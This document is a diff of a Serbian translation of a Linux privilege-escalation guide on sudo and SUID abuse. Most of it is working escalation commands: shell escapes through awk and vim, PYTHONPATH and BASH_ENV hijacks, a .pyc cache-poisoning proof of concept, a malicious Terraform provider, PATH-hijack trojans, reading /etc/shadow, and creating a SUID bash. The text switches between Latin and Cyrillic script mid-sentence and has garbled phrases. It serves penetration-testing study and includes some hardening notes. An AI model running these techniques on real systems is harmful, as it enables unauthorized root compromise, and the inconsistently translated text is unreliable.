-Ako utvrdite da možete **da pišete u neku fasciklu iz $PATH**, možda ćete moći da eskalirate privilegije tako što ćete **napraviti backdoor u fascikli u koju možete da pišete**, pod imenom komande koju će izvršiti drugi korisnik (idealno root), a koja se **ne učitava iz fascikle navedene pre vaše fascikle u $PATH**.
+Ako utvrdite da možete **da upisujete u neku fasciklu u okviru promenljive $PATH** , možda ćete moći da eskalirate privilegije tako što ćete **napraviti backdoor u fascikli u koju možete da upisujete** , pod imenom neke komande koja će biti izvršena od strane drugog korisnika (idealno root) i koja se **ne učitava iz fascikle koja se u promenljivoj $PATH nalazi pre** vaše fascikle u koju možete da upisujete.
 
-### SUDO i SUID
+### <span class="translation-source-anchor" id="sudo-and-suid"></span>SUDO i SUID
 
-Možda vam je dozvoljeno da izvršite neku komandu pomoću sudo-a ili ona može imati suid bit. Proverite to pomoću:
+Možda vam je dozvoljeno da izvršavate određene komande pomoću sudo-a ili one mogu imati SUID bit. Proverite pomoću:
 
 ```bash
 sudo -l #Check commands you can execute with sudo
 find / -perm -4000 2>/dev/null #Find all SUID binaries
 ```
 
-Neke **neočekivane komande omogućavaju čitanje i/ili pisanje datoteka, pa čak i izvršavanje komande**.<sup>[[8]](#references)</sup> Na primer:
+Neke **neočekivane komande omogućavaju čitanje i/ili upisivanje u datoteke, pa čak i izvršavanje komande**.<sup>[[8]](#references)</sup> Na primer:
 
 ```bash
 sudo awk 'BEGIN {system("/bin/sh")}'
@@ -1237,7 +1237,7 @@ less>! <shell_comand>
 
 ### NOPASSWD
 
-Sudo konfiguracija može korisniku omogućiti da izvršava određene komande sa privilegijama drugog korisnika bez poznavanja lozinke.
+Sudo konfiguracija može korisniku da omogući izvršavanje određene komande sa privilegijama drugog korisnika, bez poznavanja lozinke.
 
 ```
 $ sudo -l
@@ -1245,23 +1245,23 @@ User demo may run the following commands on crashlab:
     (root) NOPASSWD: /usr/bin/vim
 ```
 
-U ovom primeru korisnik demo može da pokreće vim kao root; sada je trivijalno dobiti shell dodavanjem SSH ključa u root direktorijum ili pozivanjem sh.
+U ovom primeru korisnik `demo` može da pokrene `vim` kao `root`; sada je lako dobiti shell dodavanjem SSH ključa u root direktorijum ili pozivanjem komande `sh`.
 
 ```
 sudo vim -c '!sh'
 ```
 
-### Bash poređenje bez navodnika u sudo skripti
+### <span class="translation-source-anchor" id="unquoted-bash-comparison-in-a-sudo-script"></span>Nepod navodnicima navedeno poređenje u Bash skripti pokrenutoj pomoću sudo-a
 
-U Bash-u je desna strana izraza `[[ "$protected" == $candidate ]]` obrazac. Ako root sudo skripta popunjava `candidate` iz datoteke koju kontroliše pozivalac, vrednost kao što je `prefix*` može da se podudari sa početkom zaštićenog niza. Različite putanje uspeha i greške mogu tada da otkriju prefix oracle. Stavite desnu stranu u navodnike (`[[ "$protected" == "$candidate" ]]`) kada je nameravano doslovno poređenje. Pre nego što poređenje bez navodnika smatrate iskoristivim, proverite stvarne sudo argumente, poreklo ulaza i vidljivo ponašanje grana. [GNU Bash manual](https://www.gnu.org/software/bash/manual/html_node/Conditional-Constructs.html) definiše ovo ponašanje obrazaca.
+U Bash-u je desna strana izraza `[[ "$protected" == $candidate ]]` obrazac. Ako sudo skripta sa root privilegijama popunjava `candidate` iz datoteke koju kontroliše pozivalac, vrednost kao što je `prefix*` može da se poklopi sa početkom zaštićenog niza. Različite putanje za uspeh i grešku mogu zatim da otkriju prefiks. Stavite desnu stranu pod navodnike (`[[ "$protected" == "$candidate" ]]`) kada je potrebno doslovno poređenje. Pre nego što nepoređenje pod navodnicima proglasite iskoristivim, proverite stvarne sudo argumente, poreklo ulaznih podataka i ponašanje grana koje se može uočiti. Priručnik za [GNU Bash](https://www.gnu.org/software/bash/manual/html_node/Conditional-Constructs.html) definiše ovo ponašanje obrazaca.
 
-### PrusаSlicer projektne datoteke pod sudo-om
+### <span class="translation-source-anchor" id="prusaslicer-project-files-under-sudo"></span>Datoteke projekata PrusaSlicer-a pokrenute pomoću sudo-a
 
-Neograničeno sudo ovlašćenje za pokretanje `prusaslicer` ili `prusa-slicer` sa root privilegijama zaslužuje proveru ako pozivalac može da izabere `.3mf` projekat koji će se obrađivati. Projekat može da sadrži skriptu za naknadnu obradu koja se pokreće pri izvozu G-code-a; posebno napravljeni projekti mogli su da izvrše komande u PrusaSlicer-u do verzije 2.6.1 ([CVE-2023-47268](https://security-tracker.debian.org/tracker/CVE-2023-47268)). Pre nego što zaključite da je granica privilegija dostižna, proverite efektivno sudo pravilo, verziju binarne datoteke i zakrpe dobavljača, izvor projekta i da li se relevantna putanja izvoza zaista izvršava. Fiksni argument projekta ili efektivna NOEXEC политика могу променити исход. Само присуство slicer-а не доказује путању за ескалацију привилегија.
+Neograničeno sudo ovlašćenje sa mogućnošću pokretanja kao root za `prusaslicer` ili `prusa-slicer` treba preispitati ako pozivalac može da bira `.3mf` projekat koji se obrađuje. Projekat može da sadrži skriptu za naknadnu obradu koja se pokreće pri izvozu G-koda; posebno pripremljeni projekti mogu da izvrše komande u programu PrusaSlicer do verzije 2.6.1 ([CVE-2023-47268](https://security-tracker.debian.org/tracker/CVE-2023-47268)). Pre nego što zaključite da je moguće doseći granicu privilegija, proverite efektivno sudo pravilo, verziju binarne datoteke i zakrpe dobavljača, izvor projekta i da li se relevantni put za izvoz zaista pokreće. Fiksni argument projekta ili efektivna politika `NOEXEC` mogu da promene ishod. Sama činjenica da je program za sečenje instaliran ne dokazuje postojanje puta za eskalaciju privilegija.
 
 ### SETENV
 
-Ова директива омогућава кориснику да **постави променљиву окружења** док нешто извршава:
+Ova direktiva omogućava korisniku da **postavi promenljivu okruženja** dok izvršava nešto:
 
 ```bash
 $ sudo -l
@@ -1269,26 +1269,26 @@ User waldo may run the following commands on admirer:
     (ALL) SETENV: /opt/scripts/admin_tasks.sh
 ```
 
-Ovaj primer, **zasnovan na HTB mašini Admirer**, bio je **ranjiv** na **PYTHONPATH hijacking** i mogao je da učita proizvoljnu Python biblioteku dok se skripta izvršavala kao root:
+Ovaj primer, **zasnovan na HTB mašini Admirer**, bio je **ranjiv** na **preuzimanje kontrole nad PYTHONPATH-om** radi učitavanja proizvoljne Python biblioteke dok se skripta izvršava kao root:
 
 ```bash
 sudo PYTHONPATH=/dev/shm/ /opt/scripts/admin_tasks.sh
 ```
 
-### Trovanje upisivog `__pycache__` / `.pyc` fajla u Python importima dozvoljenim preko sudo-a
+### <span class="translation-source-anchor" id="writable-__pycache__--pyc-poisoning-in-sudo-allowed-python-imports"></span>Trovanje upisivog `__pycache__` / `.pyc` pri Python uvozima dozvoljenim preko sudo-a
 
-Ako **Python skripta dozvoljena preko sudo-a** uvozi modul čiji paketni direktorijum sadrži **upisiv `__pycache__`**, možda možete zameniti keširani `.pyc` i izvršiti kod kao privilegovani korisnik prilikom sledećeg importa.<sup>[[30]](#references)</sup>
+Ako **Python skripta dozvoljena preko sudo-a** uvozi modul čiji direktorijum paketa sadrži **upisiv `__pycache__`**, možda možete da zamenite keširani `.pyc` i izvršite kod kao privilegovani korisnik pri sledećem uvozu.<sup>[[30]](#references)</sup>
 
 - Zašto funkcioniše:
-  - CPython čuva keš bajtkoda u `__pycache__/module.cpython-<ver>.pyc`.<sup>[[31]](#references)</sup>
-  - Interpreter proverava **zaglavlje** (magic + metapodatke vremenske oznake/hash vrednosti povezane sa izvornim kodom), a zatim izvršava marshaled code object sačuvan iza tog zaglavlja.
-  - Ako možete **da obrišete i ponovo napravite** keširanu datoteku zato što je direktorijum upisiv, možete zameniti `.pyc` fajl u vlasništvu root-a koji nije upisiv.
-- Tipičan put:
-  - `sudo -l` prikazuje Python skriptu ili omotač koji možete pokrenuti kao root.
+  - CPython skladišti keš bajtkoda u `__pycache__/module.cpython-<ver>.pyc`.<sup>[[31]](#references)</sup>.
+  - Interpreter proverava **zaglavlje** (magični broj i metapodatke vremenske oznake/haša povezane sa izvornim kodom), a zatim izvršava marshal-ovani objekat koda sačuvan iza tog zaglavlja.
+  - Ako možete da **obrišete i ponovo napravite** keširanu datoteku zato što je direktorijum upisiv, možete da zamenite i `.pyc` datoteku u vlasništvu root-a u koju ne možete da upisujete.
+- Uobičajen put:
+  - `sudo -l` prikazuje Python skriptu ili omotač koji možete da pokrenete kao root.
   - Ta skripta uvozi lokalni modul iz `/opt/app/`, `/usr/local/lib/...` itd.
   - Direktorijum `__pycache__` uvezenog modula upisiv je za vašeg korisnika ili za sve korisnike.
 
-Brza enumeracija:
+Brza provera:
 
 ```bash
 sudo -l
@@ -1296,7 +1296,7 @@ find / -type d -name __pycache__ -writable 2>/dev/null
 find / -type f -path '*/__pycache__/*.pyc' -ls 2>/dev/null
 ```
 
-Ako možete da pregledate privilegovanu skriptu, utvrdite uvezene module i putanju keša:<sup>[[32]](#references)</sup>
+Ako možete da pregledate privilegovanu skriptu, utvrdite koji se moduli uvoze i gde se nalazi njihova keširana verzija:<sup>[[32]](#references)</sup>
 
 ```bash
 grep -R "^import \\|^from " /opt/target/ 2>/dev/null
@@ -1308,20 +1308,20 @@ print(spec.cached)
 PY
 ```
 
-Tok zloupotrebe:
+Postupak zloupotrebe:
 
-1. Jednom pokrenite skriptu dozvoljenu preko sudo-a da bi Python napravio legitiman keš fajl ako već ne postoji.
-2. Pročitajte prvih 16 bajtova iz legitimnog `.pyc` fajla i ponovo ih upotrebite u zatrovanom fajlu.
-3. Kompajlirajte payload code object, primenite `marshal.dumps(...)` na njega, obrišite originalni keš fajl i ponovo ga napravite sa originalnim zaglavljem i svojim zlonamernim bytecode-om.
-4. Ponovo pokrenite skriptu dozvoljenu preko sudo-a da bi import izvršio vaš payload kao root.
+1. Pokrenite skriptu dozvoljenu preko sudo-a jednom kako bi Python napravio ispravnu keširanu datoteku, ako ona već ne postoji.
+2. Pročitajte prvih 16 bajtova iz ispravne datoteke `.pyc` i upotrebite ih u zatrovanoj datoteci.
+3. Kompajlirajte objekat koda sa korisnim sadržajem, pretvorite ga u bajtove pomoću `marshal.dumps(...)`, obrišite originalnu keširanu datoteku i ponovo je napravite tako što ćete spojiti originalno zaglavlje sa svojim zlonamernim bajtkodom.
+4. Ponovo pokrenite skriptu dozvoljenu preko sudo-a kako bi se vaš korisnički sadržaj izvršio pri uvozu kao root.
 
 Važne napomene:
 
-- Ponovna upotreba originalnog zaglavlja je ključna jer Python proverava metapodatke keša u odnosu na izvornu datoteku, a ne da li se telo bytecode-a zaista podudara sa izvornim kodom.
-- Ovo je naročito korisno kada je izvorna datoteka u vlasništvu root-a i nije upisiva, ali jeste direktorijum koji je sadrži, `__pycache__`.
-- `PYTHONDONTWRITEBYTECODE=1` i `python -B` sprečavaju Python da upisuje nove `.pyc` fajlove; **ne** sprečavaju ga da učita već postojeći, važeći keš koji je napadač zamenio. Ključno je da li korisnik sa nižim privilegijama može da zameni keš koji će privilegovani import prihvatiti. Python proverava metapodatke o vremenskoj oznaci/veličini ili hešu pre nego što učita keširani bytecode. Pogledajte [Python import reference](https://docs.python.org/3.12/reference/import.html#cached-bytecode-invalidation) i [command-line documentation](https://docs.python.org/3.12/using/cmdline.html#envvar-PYTHONDONTWRITEBYTECODE).
+- Ponovna upotreba originalnog zaglavlja je ključna jer Python proverava metapodatke keša u odnosu na izvornu datoteku, a ne da li se telo bajtkoda zaista podudara sa izvornim kodom.
+- Ovo je naročito korisno kada je izvorna datoteka u vlasništvu root-a i nije upisiva, ali jeste direktorijum `__pycache__` koji je sadrži.
+- `PYTHONDONTWRITEBYTECODE=1` i `python -B` sprečavaju Python da upisuje nove datoteke `.pyc`; one **ne** sprečavaju učitavanje već važećeg, napadačem zamenjenog keša. Ključno pitanje je da li korisnik sa nižim privilegijama može da zameni keš koji će privilegovani uvoz prihvatiti. Python proverava metapodatke o vremenskoj oznaci/veličini ili hešu pre učitavanja keširanog bajtkoda. Pogledajte [referencu za Python uvoz](https://docs.python.org/3.12/reference/import.html#cached-bytecode-invalidation) i [dokumentaciju komandne linije](https://docs.python.org/3.12/using/cmdline.html#envvar-PYTHONDONTWRITEBYTECODE).
 
-Minimalni oblik proof-of-concept-а:
+Minimalni oblik dokaza koncepta:
 
 ```python
 import marshal, pathlib, subprocess, tempfile
@@ -1340,21 +1340,21 @@ with tempfile.TemporaryDirectory() as d:
 subprocess.run(["sudo", "/opt/app/runner.py"])
 ```
 
-Ojačavanje:
+Hardening:
 
-- Uverite se da nijedan direktorijum u privilegovanoj Python putanji za uvoz nije upisiv za korisnike sa niskim privilegijama, uključujući `__pycache__`.
-- Proverite vlasništvo i dozvole direktorijuma keša, uključujući postojeće `.pyc` datoteke. Onemogućavanje upisa bytecode-a može smanjiti stvaranje novih keširanih datoteka, ali ne čini bezopasnim postojeći keš koji može da se zameni.
-- Sa lokalnim Python modulima i direktorijumima keša u koje može da se upisuje postupajte isto kao sa shell skriptama ili deljenim bibliotekama u koje može da se upisuje, a koje izvršava root.
+- Uverite se da nijedan direktorijum na putanji za uvoz privilegovanog Pythona nije upisiv korisnicima sa nižim privilegijama, uključujući `__pycache__`.
+- Proverite vlasništvo i dozvole direktorijuma keša, uključujući postojeće datoteke `.pyc`. Onemogućavanje upisivanja bajtkoda može da smanji stvaranje novih keševa, ali ne čini bezopasnim postojeći keš koji može da se zameni.
+- Sa lokalnim Python modulima i direktorijumima keša koji su upisivi postupajte isto kao sa upisivim skriptama ljuske ili deljenim bibliotekama koje izvršava root.
 
-### BASH_ENV očuvan preko sudo env_keep → root shell
+### <span class="translation-source-anchor" id="bash_env-preserved-via-sudo-env_keep--root-shell"></span>BASH_ENV sačuvan putem sudo env_keep → root ljuska
 
-Ako sudoers čuva `BASH_ENV` (npr. `Defaults env_keep+="ENV BASH_ENV"`), možete iskoristiti ponašanje Bash-a pri pokretanju neinteraktivnih shell-ova da biste pokrenuli proizvoljan kod kao root prilikom pozivanja dozvoljene komande.<sup>[[24]](#references)</sup>
+Ako sudoers čuva `BASH_ENV` (npr. `Defaults env_keep+="ENV BASH_ENV"`), možete da iskoristite ponašanje Bash-a pri pokretanju u neinteraktivnom režimu za izvršavanje proizvoljnog koda kao root prilikom pokretanja dozvoljene komande.<sup>[[24]](#references)</sup>
 
-- Zašto funkcioniše: U neinteraktivnim shell-ovima, Bash procenjuje `$BASH_ENV` i učitava tu datoteku pre pokретања целне скрипте. Многа sudo правила дозвољавају покретање скрипте или shell омотача. Ако sudo чува `BASH_ENV`, ваша датотека се учитава са root привилегијама.<sup>[[23]](#references)</sup>
+- Zašto ovo funkcioniše: Kod neinteraktivnih ljuski, Bash obrađuje `$BASH_ENV` i učitava tu datoteku pre pokretanja ciljne skripte. Mnoga sudo pravila dozvoljavaju pokretanje skripte ili omotača ljuske. Ako sudo čuva `BASH_ENV`, vaša datoteka se učitava sa root privilegijama.<sup>[[23]](#references)</sup>
 
-- Захтеви:
-  - sudo правило које можете да користите (било која циљна команда која неинтерактивно покреће `/bin/bash` или било која bash скрипта).
-  - `BASH_ENV` је присутан у `env_keep` (проверите помоћу `sudo -l`).
+- Requirements:
+  - Sudo pravilo koje možete da pokrenete (bilo koje odredište koje neinteraktivno poziva `/bin/bash`, ili bilo koja bash skripta).
+  - `BASH_ENV` je prisutan u `env_keep` (proverite pomoću `sudo -l`).
 
 - PoC:
 
@@ -1368,16 +1368,16 @@ BASH_ENV=/dev/shm/shell.sh sudo /usr/bin/systeminfo   # or any permitted script/
 # You should now have a root shell
 ```
 
-- Ojačavanje:
-  - Uklonite `BASH_ENV` (i `ENV`) iz `env_keep`; dajte prednost opciji `env_reset`.
-  - Izbegavajte shell omotače za komande dozvoljene preko sudo; koristite minimalne binarne fajlove.
-  - Razmotrite sudo I/O beleženje i upozoravanje kada se koriste sačuvane promenljive okruženja.
+- Hardening:
+  - Uklonite `BASH_ENV` (i `ENV`) iz `env_keep`, a prednost dajte opciji `env_reset`.
+  - Izbegavajte omotače ljuske za komande dozvoljene preko sudo-a; koristite minimalne binarne datoteke.
+  - Razmotrite sudo evidentiranje I/O operacija i upozoravanje pri upotrebi sačuvanih promenljivih okruženja.
 
-### Terraform preko sudo-a uz očuvani HOME (!env_reset)
+### <span class="translation-source-anchor" id="terraform-via-sudo-with-preserved-home-env_reset"></span>Terraform preko sudo-a uz sačuvan HOME (!env_reset)
 
-Kada sudo dozvoljava pokretanje Terraform-a kao korisnik sa većim privilegijama, `!env_reset` je znak da treba proveriti koje promenljive okruženja zaista preživljavaju to konkretno pravilo. Potvrdite efektivnu vrednost `HOME` ili `TF_CLI_CONFIG_FILE` pre nego što `.terraformrc` ili `terraform.rc` upisiv za pozivaoca smatrate aktivnom CLI konfiguracijom. Stavka `provider_installation.dev_overrides` je relevantna samo ako fiksna Terraform komanda učitava taj provider i ako pozivalac može da smesti njegov izvršni fajl u izabrani direktorijum.<sup>[[25]](#references)</sup>
+Kada sudo dozvoljava pokretanje Terraform-a kao korisnika sa višim privilegijama, `!env_reset` je znak da treba proveriti koje promenljive okruženja zaista opstaju prema tom konkretnom pravilu. Potvrdite efektivnu vrednost promenljive `HOME` ili `TF_CLI_CONFIG_FILE` pre nego što datoteku `.terraformrc` ili `terraform.rc` koju pozivalac može da menja smatrate aktivnom konfiguracijom CLI-ja. Stavka `provider_installation.dev_overrides` je relevantna samo ako fiksna Terraform komanda učitava tog provajdera i ako pozivalac može da postavi njegovu izvršnu datoteku u izabrani direktorijum.<sup>[[25]](#references)</sup>
 
-- Usmerite potrebni provider na direktorijum u koji može da se upisuje i postavite zlonamerni plugin nazvan po provider-u (npr. `terraform-provider-examples`):
+- Усмерите обавезног добављача ка директоријуму у који може да уписује и поставите злонамерни додатак назван по добављачу (нпр. `terraform-provider-examples`):
 
 ```hcl
 # ~/.terraformrc
@@ -1400,11 +1400,11 @@ chmod +x /dev/shm/terraform-provider-examples
 sudo /usr/bin/terraform -chdir=/opt/examples apply
 ```
 
-Terraform neće uspeti da obavi Go plugin handshake, ali će izvršiti payload kao root pre nego što se sruši, ostavljajući SUID shell.
+Terraform неће успети да обави руковање са Go додатком, али ће пре него што се угаси покренути корисни терет као root и оставити SUID шкољку.
 
-### TF_VAR overrides + zaobilaženje validacije simboličkih linkova
+### <span class="translation-source-anchor" id="tf_var-overrides--symlink-validation-bypass"></span>Заобилажење провере симболичких веза + замене променљивих TF_VAR
 
-Terraform promenljive mogu se proslediti pomoću promenljivih okruženja `TF_VAR_<name>` ako ih konkretno sudo pravilo čuva. Za **čitanje** preko simboličkog linka na izvoru potreban je i provider koji prati link i kopira zaštićeni sadržaj na odredište čitljivo pozivaocu. Za **pisanje** preko simboličkog linka na odredištu zasebno su potrebni unos odredišta pod kontrolom pozivaoca i privilegovani provider koji ga prati pri upisu; naknadno pokrenut zakazani posao samo je jedna od mogućih posledica. Pre testiranja bilo koje rute, proverite tačno sudo ovlašćenje, relevantne `.tf` datoteke, izabranu CLI konfiguraciju i vlasništvo nad putanjama pomoću komandi koje samo čitaju podatke, kao što su `sudo -l`, `stat` i `readlink`. Slabe leksičke provere, poput `strcontains(var.source_path, "/root/examples/") && !strcontains(var.source_path, "..")`, ne razrešavaju simboličke linkove:<sup>[[25]](#references)</sup>
+Terraform променљиве се могу проследити путем `TF_VAR_<name>` променљивих окружења ако их одређено sudo правило чува. За **читање** преко симболичке везе извора потребан је и добављач који прати везу и копира заштићени садржај на одредиште доступно позиваоцу. За **упис** преко симболичке везе одредишта засебно је потребан унос одредишта који контролише позивалац и привилеговани добављач који прати везу при упису; каснији заказани посао само је једна од могућих последица. Пре тестирања било ког приступа, прегледајте тачно sudo одобрење, релевантне `.tf` датотеке, изабрану конфигурацију CLI-ја и власништво над путањама помоћу само команди за читање, као што су `sudo -l`, `stat` и `readlink`. Слабе лексичке провере као што је `strcontains(var.source_path, "/root/examples/") && !strcontains(var.source_path, "..")` не разрешавају симболичке везе:<sup>[[25]](#references)</sup>
 
 ```bash
 mkdir -p /dev/shm/root/examples
@@ -1413,23 +1413,23 @@ TF_VAR_source_path=/dev/shm/root/examples/flag sudo /usr/bin/terraform -chdir=/o
 cat /home/$USER/docker/previous/public/examples/flag
 ```
 
-Terraform razrešava simboličku vezu i kopira stvarni `/root/root.txt` na lokaciju dostupnu napadaču za čitanje. Isti pristup može da se koristi za **upisivanje** u privilegovane putanje tako što se unapred naprave simboličke veze na odredištu (npr. da pokazuju na odredišnu putanju provajdera unutar `/etc/cron.d/`).
+Terraform разрешава симболичку везу и копира стварну датотеку `/root/root.txt` на одредиште читљиво нападачу. Исти приступ може да се употреби за **упис** у привилеговане путање тако што се унапред направе симболичке везе одредишта (нпр. усмери се одредишна путања добављача унутар `/etc/cron.d/`).
 
 ### requiretty / !requiretty
 
-Na nekim starijim distribucijama, sudo može biti konfigurisan sa opcijom `requiretty`, koja primorava sudo da se pokreće samo iz interaktivnog TTY-ja. Ako je postavljena opcija `!requiretty` (ili opcija nije prisutna), sudo može da se izvršava iz neinteraktivnih konteksta, kao što su reverse shell-ovi, cron poslovi ili skripte.
+На неким старијим дистрибуцијама, sudo може бити подешен са опцијом `requiretty`, која приморава sudo да се покреће само из интерактивног TTY-ја. Ако је постављено `!requiretty` (или опција изостаје), sudo може да се извршава из неинтерактивних окружења као што су обрнуте шкољке, cron послови или скрипте.
 
 ```bash
 Defaults !requiretty
 ```
 
-Ovo samo po sebi nije direktna ranjivost, ali proširuje situacije u kojima se sudo pravila mogu zloupotrebiti bez potrebe za punim PTY-jem.
+Ово само по себи није директна рањивост, али проширује ситуације у којима се sudo правила могу злоупотребити без потребе за пуним PTY-јем.
 
-### Sudo env_keep+=PATH / nesiguran secure_path → PATH hijack
+### <span class="translation-source-anchor" id="sudo-env_keeppath--insecure-secure_path--path-hijack"></span>Sudo env_keep+=PATH / небезбедан secure_path → отимање PATH-а
 
-Ako `sudo -l` prikazuje `env_keep+=PATH` ili `secure_path` koji sadrži direktorijume u koje napadač može da upisuje (npr. `/home/<user>/bin`), nequalifikovana spoljašnja komanda unutar cilja koji sudo dozvoljava može biti zasenjena.<sup>[[3]](#references)</sup> I izostanak efektivnog `secure_path` vredi proveriti **ako** sudo okruženje komande čuva `PATH` koji kontroliše pozivalac; sam izostanak ne dokazuje da je tako. Pročitajte dozvoljenu skriptu bez pokretanja, a zatim proverite tačno RunAs pravilo i pravilo za argumente, efektivnu putanju za pretragu komandi i raniji direktorijum u koji može da se upisuje i kroz koji može da se prolazi, a koji sadrži ime komande. Autentifikacija, `NOEXEC`, shell builtins i apsolutne putanje do komandi mogu da promene ishod.
+Ако `sudo -l` приказује `env_keep+=PATH` или `secure_path` који садржи ставке у које нападач може да уписује (нпр. `/home/<user>/bin`), неквалификована спољна команда унутар циља дозвољеног преко sudo-а може бити замењена.<sup>[[3]](#references)</sup> И одсуство ефективног `secure_path` заслужује проверу **ако** окружење команде под sudo-ом чува путању коју контролише позивалац `PATH`; само одсуство не доказује да је то случај. Прочитајте дозвољену скрипту без покретања, а затим проверите тачно правило за RunAs и аргументе, ефективну путању претраге команди и неки ранији директоријум који је могуће мењати и претраживати, а који садржи име команде. Аутентификација, `NOEXEC`, уграђене команде шкољке и апсолутне путање до команди могу утицати на исход.
 
-- Zahtevi: sudo pravilo (često `NOPASSWD`) koje pokreće skriptu/binarnu datoteku koja poziva komande bez apsolutnih putanja (`free`, `df`, `ps` itd.) i upisiva PATH stavka koja se prva pretražuje.
+- Услови: sudo правило (често `NOPASSWD`) које покреће скрипту/бинарну датотеку која позива команде без апсолутних путања (`free`, `df`, `ps` итд.) и уписива ставка PATH-а која се прва претражује.
 
 ```bash
 cat > ~/bin/free <<'EOF'
@@ -1441,8 +1441,8 @@ sudo /usr/local/bin/system_status.sh   # calls free → runs our trojan
 bash -p                                # root shell via SUID bit
 ```
 
-### Zaobilaženje putanja pri izvršavanju pomoću Sudo-a
-**Skočite** da biste pročitali druge datoteke ili koristite **symlinks**. Na primer, u sudoers datoteci: _hacker10 ALL= (root) /bin/less /var/log/\*_
+### <span class="translation-source-anchor" id="sudo-execution-bypassing-paths"></span>Извршавање sudo-а које заобилази путање
+**Пређите** на читање других датотека или користите **симболичке везе**. На пример, у датотеци sudoers: _hacker10 ALL= (root) /bin/less /var/log/\*_
 
 ```bash
 sudo less /var/logs/anything
@@ -1454,18 +1454,18 @@ ln /etc/shadow /var/log/new
 sudo less /var/log/new #Use symlinks to read any file
 ```
 
-Ako se koristi **wildcard** (\*), još je lakše:
+Ако се користи **џокер-знак** (\*), још је лакше:
 
 ```bash
 sudo less /var/log/../../etc/shadow #Read shadow
 sudo less /var/log/something /etc/shadow #Red 2 files
 ```
 
-**Mere zaštite**: [https://blog.compass-security.com/2012/10/dangerous-sudoers-entries-part-5-recapitulation/](https://blog.compass-security.com/2012/10/dangerous-sudoers-entries-part-5-recapitulation/)
+**Мере заштите**: [https://blog.compass-security.com/2012/10/dangerous-sudoers-entries-part-5-recapitulation/](https://blog.compass-security.com/2012/10/dangerous-sudoers-entries-part-5-recapitulation/)
 
-### Sudo komanda/SUID binarni fajl bez putanje do komande
+### <span class="translation-source-anchor" id="sudo-commandsuid-binary-without-command-path"></span>Sudo команда/SUID бинарна датотека без путање до команде
 
-Ako je **sudo dozvola** data za jednu komandu **bez navođenja putanje**: _hacker10 ALL= (root) less_, možete to da iskoristite tako što ćete promeniti promenljivu PATH
+Ako je **sudo dozvola** dodeljena jednoj komandi **bez navođenja putanje**: _hacker10 ALL= (root) less_ , možete to da iskoristite promenom promenljive PATH
 
 ```bash
 export PATH=/tmp:$PATH
@@ -1473,32 +1473,32 @@ export PATH=/tmp:$PATH
 sudo less
 ```
 
-Ova tehnika može da se koristi i ako **suid** binarni fajl **izvršava drugu komandu bez navođenja putanje do nje (uvek proverite sadržaj neobičnog SUID binarnog fajla pomoću** _**strings**_**)**.
+Ova tehnika može da se koristi i ako **suid** binarna datoteka **izvršava drugu komandu bez navođenja putanje do nje (uvek proverite pomoću** _**strings**_ **sadržaj sumnjive SUID binarne datoteke)**.
 
-[Payload primeri za izvršavanje.](../../processes-crontab-systemd-dbus/payloads-to-execute.md)
+[Primeri korisnog tereta za izvršavanje.](../../processes-crontab-systemd-dbus/payloads-to-execute.md)
 
-### SUID binarni fajl sa putanjom do komande
+### <span class="translation-source-anchor" id="suid-binary-with-command-path"></span>SUID binarna datoteka sa putanjom do komande
 
-Ako **suid** binarni fajl **izvršava drugu komandu uz navođenje putanje**, možete da pokušate da **izvezete funkciju** čije je ime isto kao ime komande koju suid fajl poziva.
+Ako **suid** binarna datoteka **izvršava drugu komandu uz navođenje putanje do nje**, možete pokušati da **izvezete funkciju** nazvanu po komandi koju poziva suid datoteka.
 
-Na primer, ako suid binarni fajl poziva _**/usr/sbin/service apache2 start**_, pokušajte da napravite i izvezete funkciju:
+Na primer, ako suid binarna datoteka poziva _**/usr/sbin/service apache2 start**_ , pokušajte da napravite funkciju i izvezete je:
 
 ```bash
 function /usr/sbin/service() { cp /bin/bash /tmp && chmod +s /tmp/bash && /tmp/bash -p; }
 export -f /usr/sbin/service
 ```
 
-Zatim, kada pozovete SUID binarnu datoteku, ova funkcija će biti izvršena
+Zatim, kada pozovete suid binarnu datoteku, izvršiće se ta funkcija
 
-### Prilagođeni SUID omotači za kopiranje
+### <span class="translation-source-anchor" id="custom-suid-copy-wrappers"></span>Prilagođene SUID omotnice za kopiranje
 
-SUID alat u vlasništvu root-a koji prihvata putanje izvora i odredišta može preći dve različite granice poverenja. Ako sastavlja shell komandu od bilo kog argumenta (na primer, prosleđivanjem sastavljene `cp` komande funkciji `system()`), shell metaznakovi mogu da pokrenu drugu komandu sa njegovim efektivnim privilegijama. Čak i ako bezbedno poziva `cp`, bez shell-a, neograničeno odredište može omogućiti proizvoljno privilegovano upisivanje u datoteke kao što je `/etc/passwd`. Proverite obradu argumenata u omotaču, ponašanje efektivnog UID-a, ograničenja odredišta i da li kopirana datoteka zadržava sadržaj koji kontroliše pozivalac; generička greška `cp` komande ili samo SUID bit ne dokazuju da postoji bilo koji od ovih problema. Pre bilo kakvog ručnog testiranja, pasivno proverite binarnu datoteku i njene dozvole.
+SUID uslužni program u vlasništvu root korisnika koji prihvata putanje izvora i odredišta može preći dve različite granice poverenja. Ako sastavlja komandu ljuske iz bilo kog od argumenata (na primer, prosleđivanjem konstruisane komande `cp` funkciji `system()`), metaznakovi ljuske mogu da izvrše drugu komandu sa efektivnim privilegijama programa. Čak i ako bezbedno poziva `cp` bez ljuske, neograničeno odredište može da omogući proizvoljno pisanje privilegijama u datoteke kao što je `/etc/passwd`. Proverite obradu argumenata omotnice, ponašanje efektivnog UID-a, ograničenja odredišta i da li kopirana datoteka zadržava sadržaj koji kontroliše pozivalac; generička greška komande `cp` ili sam SUID bit nisu dokaz ni za jednu od ovih mogućnosti. Pasivno utvrdite binarnu datoteku i dozvole pre bilo kakvog ručnog testiranja.
 
-### Skripta sa dozvolom za upis koju izvršava SUID omotač
+### <span class="translation-source-anchor" id="writable-script-executed-by-a-suid-wrapper"></span>Izmenljiva skripta koju izvršava SUID omotnica
 
-Česta pogrešna konfiguracija prilagođene aplikacije je SUID binarna datoteka u vlasništvu root-a koja izvršava skriptu, dok korisnici sa niskim privilegijama imaju dozvolu za upis u samu skriptu.
+Česta pogrešna konfiguracija prilagođene aplikacije jeste SUID omotnica binarne datoteke u vlasništvu root korisnika koja izvršava skriptu, dok samu skriptu mogu da menjaju korisnici sa niskim privilegijama.
 
-Tipičan obrazac:
+Uobičajeni obrazac:
 
 ```c
 int main(void) {
@@ -1506,7 +1506,7 @@ int main(void) {
 }
 ```
 
-Ako se u `/usr/local/bin/backup.sh` može pisati, možete dodati payload komande, a zatim izvršiti SUID wrapper:
+Ako je `/usr/local/bin/backup.sh` izmenljiva, možete da dodate komande korisnog tereta, a zatim da izvršite SUID omotnicu:
 
 ```bash
